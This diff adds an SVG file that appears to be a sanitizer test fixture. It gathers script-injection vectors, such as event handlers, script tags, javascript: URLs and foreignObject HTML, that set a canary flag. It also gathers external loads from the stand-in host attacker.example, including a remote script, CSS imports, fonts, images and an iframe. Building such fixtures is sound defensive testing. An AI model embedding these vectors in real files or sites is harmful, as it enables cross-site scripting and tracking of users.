@@ -1,0 +1,27 @@
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 100 100" onload="window.top.__svgScriptRan = 'onload'">
+  <script>window.top.__svgScriptRan = 'script';</script>
+  <script href="https://attacker.example/remote.js"/>
+  <style>
+    @import url("https://attacker.example/import.css");
+    .leak { fill: url(https://attacker.example/fill.png); stroke: red; }
+    #named { cursor: url(https://attacker.example/cursor.cur), pointer; }
+    @font-face { font-family: leak; src: url("https://attacker.example/font.woff"); }
+  </style>
+  <foreignObject width="10" height="10">
+    <body xmlns="http://www.w3.org/1999/xhtml">
+      <img src="https://attacker.example/foreign.png" onerror="window.top.__svgScriptRan = 'onerror'"/>
+      <iframe src="https://attacker.example/frame.html"></iframe>
+    </body>
+  </foreignObject>
+  <a href="javascript:window.top.__svgScriptRan = 'link'" xlink:href="https://attacker.example/link">
+    <rect id="linked" class="leak" x="10" y="10" width="30" height="20" onclick="window.top.__svgScriptRan = 'onclick'" style="stroke-width: 2"/>
+  </a>
+  <image id="picture" href="https://attacker.example/image.png" xlink:href="https://attacker.example/image-xlink.png" width="5" height="5"/>
+  <use id="sprite" href="https://attacker.example/sprites.svg#x"/>
+  <path id="named" data-note="&lt;script&gt;window.top.__svgScriptRan = 'note'&lt;/script&gt;" d="M50 50L80 80" stroke="javascript:alert(7)" fill="url(https://attacker.example/paint.svg#g)"/>
+  <circle id="dot" cx="70" cy="30" r="8" fill="teal">
+    <animate attributeName="r" to="40" dur="1s" onbegin="window.top.__svgScriptRan = 'onbegin'"/>
+    <set attributeName="fill" to="url(https://attacker.example/set.png)"/>
+  </circle>
+  <text id="words" x="5" y="95" font-family="leak">text in a font from outside</text>
+</svg>
